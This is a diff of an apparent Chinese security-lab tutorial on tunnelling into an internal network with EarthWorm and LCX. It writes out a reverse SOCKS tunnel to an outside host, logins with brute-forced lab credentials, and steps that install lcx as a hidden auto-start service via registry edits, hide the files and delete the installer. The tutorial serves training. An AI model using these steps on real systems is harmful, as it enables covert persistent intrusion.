@@ -29,48 +29,40 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <li>交换机/路由：交换机 4台；路由器 1台；</li>
 <li>软件：EarthWorm；Lcx；SocksCap64；instsrvsrvany</li>
 </ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9e61f71cfb99.webp">
-        <img src="/images/security/sec-9e61f71cfb99.webp"
-             alt="LCX 端口转发：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
-    </a>
-</div>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9e61f71cfb99.webp">
+    <img src="/images/security/sec-9e61f71cfb99.webp"
+         alt="LCX 端口转发：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+</a>
 </p>
 <h2 id="实验预期">【实验预期】</h2><p>1.在内网服务器中使用LCX工具进行端口转发。
 2.使用LCX工具在攻击机1-Windows开启监听模式。
 3.使用LCX工具在门户网站1开启端口转发。
 4.远程本地端口4444，成功登录并绕过防火墙限制。</p>
 <h2 id="实验步骤">【实验步骤】</h2><h3 id="1前期准备工作">1.前期准备工作</h3><h4 id="1登录攻击机2-windows">（1）登录攻击机2-Windows</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9e61f71cfb99.webp">
-        <img src="/images/security/sec-9e61f71cfb99.webp"
-             alt="LCX 端口转发：（1）登录攻击机2-Windows 配图 2"
-             
-             loading="lazy" decoding="async" width="1052" height="712"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9e61f71cfb99.webp">
+    <img src="/images/security/sec-9e61f71cfb99.webp"
+         alt="LCX 端口转发：（1）登录攻击机2-Windows 配图 2"
+         
+         loading="lazy" decoding="async" width="1052" height="712"/>
+</a>
 </p>
 <p>双击打开桌面【工具】文件夹，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-eb2e975dec05.webp">
-        <img src="/images/security/sec-eb2e975dec05.webp"
-             alt="LCX 端口转发：（1）登录攻击机2-Windows 配图 3"
-             
-             loading="lazy" decoding="async" width="946" height="506"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-eb2e975dec05.webp">
+    <img src="/images/security/sec-eb2e975dec05.webp"
+         alt="LCX 端口转发：（1）登录攻击机2-Windows 配图 3"
+         
+         loading="lazy" decoding="async" width="946" height="506"/>
+</a>
 </p>
 <p>在此文件夹空白处，右键弹出菜单，单击选择【在此处打开命令提示符】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b3e6193db724.webp">
-        <img src="/images/security/sec-b3e6193db724.webp"
-             alt="LCX 端口转发：（1）登录攻击机2-Windows 配图 4"
-             
-             loading="lazy" decoding="async" width="325" height="364"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b3e6193db724.webp">
+    <img src="/images/security/sec-b3e6193db724.webp"
+         alt="LCX 端口转发：（1）登录攻击机2-Windows 配图 4"
+         
+         loading="lazy" decoding="async" width="325" height="364"/>
+</a>
 </p>
 <h4 id="2使用ew开启反向代理服务">（2）使用ew开启反向代理服务</h4><p>弹出命令提示符窗口，输入以下命令并按回车，使用EarthWorm工具反向代理隧道，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -81,14 +73,12 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ew -s rcsocks -l 1080 -e 8088
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9aa625ad85fe.webp">
-        <img src="/images/security/sec-9aa625ad85fe.webp"
-             alt="LCX 端口转发：（2）使用ew开启反向代理服务 配图 5"
-             
-             loading="lazy" decoding="async" width="634" height="107"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9aa625ad85fe.webp">
+    <img src="/images/security/sec-9aa625ad85fe.webp"
+         alt="LCX 端口转发：（2）使用ew开启反向代理服务 配图 5"
+         
+         loading="lazy" decoding="async" width="634" height="107"/>
+</a>
 </p>
 <blockquote>
 <p>注：由第八单元的8.1.1子任务，搭建EarthWorm工具反向代理隧道。</p>
@@ -102,14 +92,12 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-69a771be37c8.webp">
-        <img src="/images/security/sec-69a771be37c8.webp"
-             alt="LCX 端口转发：（3）使用ew连接服务端 配图 6"
-             
-             loading="lazy" decoding="async" width="527" height="131"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-69a771be37c8.webp">
+    <img src="/images/security/sec-69a771be37c8.webp"
+         alt="LCX 端口转发：（3）使用ew连接服务端 配图 6"
+         
+         loading="lazy" decoding="async" width="527" height="131"/>
+</a>
 </p>
 <blockquote>
 <p>注：由第六单元的6.2子任务，利用SUID方式提权添加test用户为root权限，密码为Com.1234。</p>
@@ -123,168 +111,136 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ew  -s rssocks -d 67.220.91.68 -e 8088
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b47a569174e7.webp">
-        <img src="/images/security/sec-b47a569174e7.webp"
-             alt="LCX 端口转发：（3）使用ew连接服务端 配图 7"
-             
-             loading="lazy" decoding="async" width="550" height="183"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b47a569174e7.webp">
+    <img src="/images/security/sec-b47a569174e7.webp"
+         alt="LCX 端口转发：（3）使用ew连接服务端 配图 7"
+         
+         loading="lazy" decoding="async" width="550" height="183"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-033726646b9c.webp">
-        <img src="/images/security/sec-033726646b9c.webp"
-             alt="LCX 端口转发：（3）使用ew连接服务端 配图 8"
-             
-             loading="lazy" decoding="async" width="689" height="181"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-033726646b9c.webp">
+    <img src="/images/security/sec-033726646b9c.webp"
+         alt="LCX 端口转发：（3）使用ew连接服务端 配图 8"
+         
+         loading="lazy" decoding="async" width="689" height="181"/>
+</a>
 </p>
 <h4 id="4配置socks代理客户端并远程连接内网服务器">（4）配置socks代理客户端并远程连接内网服务器</h4><p>依次双击打开桌面【工具】→【SocksCap64-4.7】，并双击打开【SocksCap64.exe】代理客户端程序，弹出代理客户端程序窗口如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-55ffc173cb08.webp">
-        <img src="/images/security/sec-55ffc173cb08.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 9"
-             
-             loading="lazy" decoding="async" width="1205" height="624"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-55ffc173cb08.webp">
+    <img src="/images/security/sec-55ffc173cb08.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 9"
+         
+         loading="lazy" decoding="async" width="1205" height="624"/>
+</a>
 </p>
 <blockquote>
 <p>注：打开程序会慢些。</p>
 </blockquote>
 <p>在代理客户端程序窗口中，双击代理按钮，进入代理配置界面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f6892d0e296a.webp">
-        <img src="/images/security/sec-f6892d0e296a.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 10"
-             
-             loading="lazy" decoding="async" width="653" height="123"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f6892d0e296a.webp">
+    <img src="/images/security/sec-f6892d0e296a.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 10"
+         
+         loading="lazy" decoding="async" width="653" height="123"/>
+</a>
 </p>
 <p>单击【+】按钮，弹出配置内容，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-63d44c6cac6d.webp">
-        <img src="/images/security/sec-63d44c6cac6d.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 11"
-             
-             loading="lazy" decoding="async" width="1050" height="602"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-63d44c6cac6d.webp">
+    <img src="/images/security/sec-63d44c6cac6d.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 11"
+         
+         loading="lazy" decoding="async" width="1050" height="602"/>
+</a>
 </p>
 <p>配置【代理地址】为127.0.0.1，【端口】配置为1080，【代理类型】配置为SOCKS5，配置完成后，单击【保存】按钮。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c61dc22c3939.webp">
-        <img src="/images/security/sec-c61dc22c3939.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 12"
-             
-             loading="lazy" decoding="async" width="1046" height="433"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c61dc22c3939.webp">
+    <img src="/images/security/sec-c61dc22c3939.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 12"
+         
+         loading="lazy" decoding="async" width="1046" height="433"/>
+</a>
 </p>
 <p>双击桌面的【远程桌面连接】图标，打开远程桌面连接，单击下拉【显示选项(O)】按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-65cf6acdd773.webp">
-        <img src="/images/security/sec-65cf6acdd773.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 13"
-             
-             loading="lazy" decoding="async" width="1198" height="859"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-65cf6acdd773.webp">
+    <img src="/images/security/sec-65cf6acdd773.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 13"
+         
+         loading="lazy" decoding="async" width="1198" height="859"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-08647aa360af.webp">
-        <img src="/images/security/sec-08647aa360af.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 14"
-             
-             loading="lazy" decoding="async" width="549" height="372"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-08647aa360af.webp">
+    <img src="/images/security/sec-08647aa360af.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 14"
+         
+         loading="lazy" decoding="async" width="549" height="372"/>
+</a>
 </p>
 <p>配置远程桌面连接的计算机地址【10.0.18.22】，配置用户名为【xiaowang@zhida.com】，并勾选【允许我保存凭据】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-daaba293db00.webp">
-        <img src="/images/security/sec-daaba293db00.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 15"
-             
-             loading="lazy" decoding="async" width="552" height="708"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-daaba293db00.webp">
+    <img src="/images/security/sec-daaba293db00.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 15"
+         
+         loading="lazy" decoding="async" width="552" height="708"/>
+</a>
 </p>
 <blockquote>
 <p>注：由第八单元的8.1.1子任务通过隧道代理横向渗透爆破出10.0.18.22的用户名和密码，用户名为【xiaowang@zhida.com】，密码为【Xw@A0107.】。</p>
 </blockquote>
 <p>按下回车键，弹出窗口，填写密码为【Xw@A0107.】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-59c7f32d1baf.webp">
-        <img src="/images/security/sec-59c7f32d1baf.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 16"
-             
-             loading="lazy" decoding="async" width="786" height="582"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-59c7f32d1baf.webp">
+    <img src="/images/security/sec-59c7f32d1baf.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 16"
+         
+         loading="lazy" decoding="async" width="786" height="582"/>
+</a>
 </p>
 <p>弹出窗口，等待连接，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-48e1af957f99.webp">
-        <img src="/images/security/sec-48e1af957f99.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 17"
-             
-             loading="lazy" decoding="async" width="840" height="306"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-48e1af957f99.webp">
+    <img src="/images/security/sec-48e1af957f99.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 17"
+         
+         loading="lazy" decoding="async" width="840" height="306"/>
+</a>
 </p>
 <p>弹出窗口，单击【是（Y）】按钮，并勾选【不再询问我是否连接到此计算机】进入远程桌面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-740b724722d9.webp">
-        <img src="/images/security/sec-740b724722d9.webp"
-             alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 18"
-             
-             loading="lazy" decoding="async" width="790" height="891"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-740b724722d9.webp">
+    <img src="/images/security/sec-740b724722d9.webp"
+         alt="LCX 端口转发：（4）配置socks代理客户端并远程连接内网服务器 配图 18"
+         
+         loading="lazy" decoding="async" width="790" height="891"/>
+</a>
 </p>
 <h3 id="2在内网服务器中使用lcx工具进行端口转发">2.在内网服务器中使用LCX工具进行端口转发</h3><h4 id="1复制lcx到远程目标的目录下">（1）复制LCX到远程目标的目录下</h4><p>弹出远程目标的窗口桌面，打开桌面上的【此电脑】，在地址栏输入【%userprofile%\AppData】并按回车进入<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录，如下图所示。（需提前关闭隐藏文件）</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-4030da177df4.webp">
-        <img src="/images/security/sec-4030da177df4.webp"
-             alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 19"
-             
-             loading="lazy" decoding="async" width="1390" height="600"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-4030da177df4.webp">
+    <img src="/images/security/sec-4030da177df4.webp"
+         alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 19"
+         
+         loading="lazy" decoding="async" width="1390" height="600"/>
+</a>
 </p>
 <p>将攻击机1-Windows【工具】文件夹中的三个【lcx.exe】、【instsrv.exe】、【srvany.exe】程序复制到目标内网机器10.0.18.22的<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录下，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7aae903a01de.webp">
-        <img src="/images/security/sec-7aae903a01de.webp"
-             alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 20"
-             
-             loading="lazy" decoding="async" width="1440" height="824"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7aae903a01de.webp">
+    <img src="/images/security/sec-7aae903a01de.webp"
+         alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 20"
+         
+         loading="lazy" decoding="async" width="1440" height="824"/>
+</a>
 </p>
 <p>单击目标内网机器10.0.18.22的开始菜单按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-bf7c47887bf7.webp">
-        <img src="/images/security/sec-bf7c47887bf7.webp"
-             alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 21"
-             
-             loading="lazy" decoding="async" width="556" height="538"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-bf7c47887bf7.webp">
+    <img src="/images/security/sec-bf7c47887bf7.webp"
+         alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 21"
+         
+         loading="lazy" decoding="async" width="556" height="538"/>
+</a>
 </p>
 <p>直接输入cmd，弹出【命令提示符】图标，右键【命令提示符】图标并选择【以管理员身份运行】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-fa1656313cd0.webp">
-        <img src="/images/security/sec-fa1656313cd0.webp"
-             alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 22"
-             
-             loading="lazy" decoding="async" width="556" height="910"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-fa1656313cd0.webp">
+    <img src="/images/security/sec-fa1656313cd0.webp"
+         alt="LCX 端口转发：（1）复制LCX到远程目标的目录下 配图 22"
+         
+         loading="lazy" decoding="async" width="556" height="910"/>
+</a>
 </p>
 <h4 id="2安装lcx自启动服务">（2）安装lcx自启动服务</h4><p>输入以下命令并按回车，使用Instsrv程序可以给系统安装名为【test】服务，并以Srvany程序以服务的方式运行，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -295,14 +251,12 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">C:\Users\xiaowang.ZHIDA\AppData\instsrv.exe test C:\Users\xiaowang.ZHIDA\AppData\srvany.exe
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6fb2087b0ba6.webp">
-        <img src="/images/security/sec-6fb2087b0ba6.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 23"
-             
-             loading="lazy" decoding="async" width="1329" height="327"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6fb2087b0ba6.webp">
+    <img src="/images/security/sec-6fb2087b0ba6.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 23"
+         
+         loading="lazy" decoding="async" width="1329" height="327"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用attrib命令将【lcx.exe、srvany.exe】两个文件添加隐藏文件属性，并将【instsrv.exe】文件删除，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -317,14 +271,12 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 </span></span><span class="line"><span class="cl">del C:\Users\xiaowang.ZHIDA\AppData\instsrv.exe
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f770630e5e0b.webp">
-        <img src="/images/security/sec-f770630e5e0b.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 24"
-             
-             loading="lazy" decoding="async" width="1015" height="226"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f770630e5e0b.webp">
+    <img src="/images/security/sec-f770630e5e0b.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 24"
+         
+         loading="lazy" decoding="async" width="1015" height="226"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用reg命令添加<code>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\test</code>该注册表test服务的【Parameters】项，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -335,14 +287,12 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg add HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\test\Parameters
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-312e5a0fc1ec.webp">
-        <img src="/images/security/sec-312e5a0fc1ec.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 25"
-             
-             loading="lazy" decoding="async" width="1327" height="102"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-312e5a0fc1ec.webp">
+    <img src="/images/security/sec-312e5a0fc1ec.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 25"
+         
+         loading="lazy" decoding="async" width="1327" height="102"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用reg命令添加<code>reg add HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\test\Parameters</code>的Application的键，和值为lcx端口转发工具的绝对路径，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -353,14 +303,12 @@ Windows提供了两个小工具instsrv.exe和srvany.exe来把任何应用包装�
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg add HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\test\Parameters   /v Application /t REG_SZ /d &#34;C:\Users\xiaowang.ZHIDA\AppData\lcx.exe&#34;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b0611d57fd83.webp">
-        <img src="/images/security/sec-b0611d57fd83.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 26"
-             
-             loading="lazy" decoding="async" width="1353" height="148"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b0611d57fd83.webp">
+    <img src="/images/security/sec-b0611d57fd83.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 26"
+         
+         loading="lazy" decoding="async" width="1353" height="148"/>
+</a>
 </p>
 <blockquote>
 <p>注：Application值为你要作为服务运行的程序地址。
@@ -375,14 +323,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg add HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\test\Parameters   /v AppDirectory  /t REG_SZ /d &#39;C:\Users\xiaowang.ZHIDA\AppData\\&#39;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-cf4c748daef9.webp">
-        <img src="/images/security/sec-cf4c748daef9.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 27"
-             
-             loading="lazy" decoding="async" width="1339" height="175"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-cf4c748daef9.webp">
+    <img src="/images/security/sec-cf4c748daef9.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 27"
+         
+         loading="lazy" decoding="async" width="1339" height="175"/>
+</a>
 </p>
 <blockquote>
 <p>注：AppDirectory值为你要作为服务运行的程序所在文件夹路径。</p>
@@ -396,26 +342,22 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg add HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\test\Parameters   /v AppParameters /t REG_SZ /d &#34; -tran 1111 127.0.0.1 3389&#34;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6b2438295795.webp">
-        <img src="/images/security/sec-6b2438295795.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 28"
-             
-             loading="lazy" decoding="async" width="1342" height="157"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6b2438295795.webp">
+    <img src="/images/security/sec-6b2438295795.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 28"
+         
+         loading="lazy" decoding="async" width="1342" height="157"/>
+</a>
 </p>
 <blockquote>
 <p>注：AppParameters值为你要作为服务运行的程序启动所需要的参数。</p>
 </blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-5f8403dd773d.webp">
-        <img src="/images/security/sec-5f8403dd773d.webp"
-             alt="LCX 端口转发：（2）安装lcx自启动服务 配图 29"
-             
-             loading="lazy" decoding="async" width="1351" height="331"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5f8403dd773d.webp">
+    <img src="/images/security/sec-5f8403dd773d.webp"
+         alt="LCX 端口转发：（2）安装lcx自启动服务 配图 29"
+         
+         loading="lazy" decoding="async" width="1351" height="331"/>
+</a>
 </p>
 <h4 id="3使用lcx工具转发本地端口3389至本地端口1111">（3）使用lcx工具转发本地端口3389至本地端口1111</h4><p>输入以下命令并按回车，使用sc命令启动test的服务，完成后关闭该远程窗口，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -426,24 +368,20 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sc start test
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d9c334872be1.webp">
-        <img src="/images/security/sec-d9c334872be1.webp"
-             alt="LCX 端口转发：（3）使用lcx工具转发本地端口3389至本地端口1111 配图 30"
-             
-             loading="lazy" decoding="async" width="1150" height="370"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d9c334872be1.webp">
+    <img src="/images/security/sec-d9c334872be1.webp"
+         alt="LCX 端口转发：（3）使用lcx工具转发本地端口3389至本地端口1111 配图 30"
+         
+         loading="lazy" decoding="async" width="1150" height="370"/>
+</a>
 </p>
 <h3 id="3使用lcx工具在攻击机1-windows开启监听模式">3.使用LCX工具在攻击机1-Windows开启监听模式</h3><p>回到攻击机1-Windows界面，在【工具】文件夹，在此文件夹空白处，右键弹出菜单，单击选择【在此处打开命令提示符】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b3e6193db724.webp">
-        <img src="/images/security/sec-b3e6193db724.webp"
-             alt="LCX 端口转发：3.使用LCX工具在攻击机1-Windows开启监听模式 配图 31"
-             
-             loading="lazy" decoding="async" width="325" height="364"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b3e6193db724.webp">
+    <img src="/images/security/sec-b3e6193db724.webp"
+         alt="LCX 端口转发：3.使用LCX工具在攻击机1-Windows开启监听模式 配图 31"
+         
+         loading="lazy" decoding="async" width="325" height="364"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用lcx端口转发工具，监听本地端口4444，并由本地端口3333转发至4444，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -454,54 +392,44 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lcx.exe –listen 4444 3333 
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2b2225c33083.webp">
-        <img src="/images/security/sec-2b2225c33083.webp"
-             alt="LCX 端口转发：3.使用LCX工具在攻击机1-Windows开启监听模式 配图 32"
-             
-             loading="lazy" decoding="async" width="1272" height="373"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2b2225c33083.webp">
+    <img src="/images/security/sec-2b2225c33083.webp"
+         alt="LCX 端口转发：3.使用LCX工具在攻击机1-Windows开启监听模式 配图 32"
+         
+         loading="lazy" decoding="async" width="1272" height="373"/>
+</a>
 </p>
 <h3 id="4使用lcx工具在门户网站1开启端口转发">4.使用LCX工具在门户网站1开启端口转发</h3><p>再次双击打开桌面上的远程桌面，单击【连接】按钮，连接目标202.1.10.34服务器，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b2903836949b.webp">
-        <img src="/images/security/sec-b2903836949b.webp"
-             alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 33"
-             
-             loading="lazy" decoding="async" width="828" height="577"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b2903836949b.webp">
+    <img src="/images/security/sec-b2903836949b.webp"
+         alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 33"
+         
+         loading="lazy" decoding="async" width="828" height="577"/>
+</a>
 </p>
